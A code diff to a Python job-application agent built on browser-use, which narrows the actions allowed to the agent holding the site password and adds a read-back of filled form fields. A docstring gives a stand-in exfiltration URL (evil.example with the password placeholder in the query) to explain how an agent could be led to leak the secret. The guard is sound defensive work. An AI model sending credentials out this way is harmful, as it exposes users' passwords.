@@ -717,7 +717,12 @@ async def _input_target_in_scope(browser_session, index, sensitive_data: dict) -
     return any(match_url_with_domain_pattern(url or "", pattern) for pattern in patterns)
 
 
-def _secret_scoped_tools() -> "Tools":
+# What the agent that clicks submit has no business doing: the form has been checked as it stands.
+_NOT_WHEN_SENDING = ["input", "upload_file", "select_dropdown", "send_keys", "navigate", "search", "evaluate", "write_file",
+                     "replace_file", "switch", "close"]
+
+
+def _secret_scoped_tools(exclude: list[str] = ()) -> "Tools":
     """
     Tools for an Agent that holds the job-site password: the password can only be TYPED, into a field
     of the site it's scoped to. browser-use 0.11.13 swaps the placeholder into the params of ANY action
@@ -725,7 +730,7 @@ def _secret_scoped_tools() -> "Tools":
     https://evil.example/?p=<secret>job_password</secret> (or evaluate / done it). Here every action but
     `input` runs without the secrets, and one that carries a placeholder is refused instead.
     """
-    tools = Tools(exclude_actions=["screenshot"])  # what Agent builds itself when use_vision=False
+    tools = Tools(exclude_actions=["screenshot", *exclude])  # what Agent builds itself when use_vision=False
     act = tools.act
 
     async def guarded_act(action, browser_session, sensitive_data=None, **kwargs):
@@ -873,7 +878,7 @@ async def _submit_with_agent(llm, browser_session, sensitive_data: dict | None,
             use_vision=False, use_judge=False, directly_open_url=False,
             # The page can mirror the typed password into the DOM (React controlled inputs keep the
             # value attribute in sync): with sensitive_data browser-use masks it in this agent's prompts.
-            tools=_secret_scoped_tools(), sensitive_data=sensitive_data,
+            tools=_secret_scoped_tools(_NOT_WHEN_SENDING), sensitive_data=sensitive_data,
         )
         history = await agent.run(max_steps=_MAX_SUBMIT_STEPS)
         ok, detail = bool(history.is_successful()), _redact(history.final_result() or "", secret)[:200]
@@ -1367,13 +1372,18 @@ _EMPTY_REQUIRED_JS = r"""() => {
 
 async def _empty_required_fields(browser_session) -> list[str]:
     """Labels of the required fields still empty on the focused page; [] if it can't be read."""
+    return await _read_empty_required(browser_session) or []
+
+
+async def _read_empty_required(browser_session) -> list[str] | None:
+    """The same, but None when the page can't be read: with nobody watching, that isn't a form with nothing missing."""
     try:
         page, _ = await _focused_page(browser_session)
         labels = json.loads(await page.evaluate(_EMPTY_REQUIRED_JS))
     except Exception as exc:
         logger.debug("empty-field check failed: %s", exc)
-        return []
-    return [str(label)[:150] for label in labels if str(label).strip()][:25] if isinstance(labels, list) else []
+        return None
+    return [str(label)[:150] for label in labels if str(label).strip()][:25] if isinstance(labels, list) else None
 
 
 # A button that sends the application, shown on the page (disabled counts: some forms enable it only once
@@ -1631,7 +1641,7 @@ async def _answered_outside_tools(browser_session, tool_filled: set[str], person
     clicked reads "checked", a word the user's own persona holds: it went unnoticed.)"""
     known = _persona_words(persona)
     out = []
-    for field in await form_widgets.filled_fields(browser_session):
+    for field in await form_widgets.filled_fields(browser_session) or []:
         label, value = field["label"], field["value"]
         if any(t and form_widgets.same_question(label, t) for t in tool_filled):
             continue
@@ -1640,6 +1650,17 @@ async def _answered_outside_tools(browser_session, tool_filled: set[str], person
             continue
         out.append(f"{label[:120] or 'A field with no label'}: {value[:80]}")
     return out[:25]
+
+
+async def _receipt(browser_session, questions: list[dict], persona: dict, tool_filled: set[str], cv_name: str) -> list[dict]:
+    """What the filled form holds, against what it should (verify.read_back), read off the page as it stands."""
+    from . import verify        # it imports agent, which imports this module
+    fields = await form_widgets.filled_fields(browser_session)
+    if fields is not None and await _read_empty_required(browser_session) is None:
+        fields = None
+    text = await form_widgets.page_text(browser_session)
+    uploads = [cv_name] if cv_name and re.search(r"\b(?:resume|résumé|cv)\b", text, re.I) else []
+    return verify.read_back(fields, questions, persona, form_widgets.same_question, tool_filled, uploads, text)
 
 
 def _with_empty_fields(notes: str, empty: list[str], left_blank: list[str] = (), self_answered: list[str] = ()) -> str:
@@ -1883,7 +1904,9 @@ async def apply_with_browser(
             # summary stays only when the agent couldn't finish, to say why.
             checked = _with_empty_fields("" if ready else summary, empty, left_blank, self_answered)
             filled = {"ready": ready, "error": agent_error, "notes": checked[:_MAX_NOTES_CHARS],
-                      "questions": questions, "empty": empty, "self_answered": self_answered}
+                      "questions": questions, "empty": empty, "self_answered": self_answered,
+                      "receipt": await _receipt(browser_session, questions, cv_profile, tool_filled,
+                                                os.path.basename(cv_upload) if cv_upload else "")}
             async for step in _finish_unattended(decide, filled, browser_session, llm, sensitive_data, job_password,
                                                  ask_code):
                 yield step
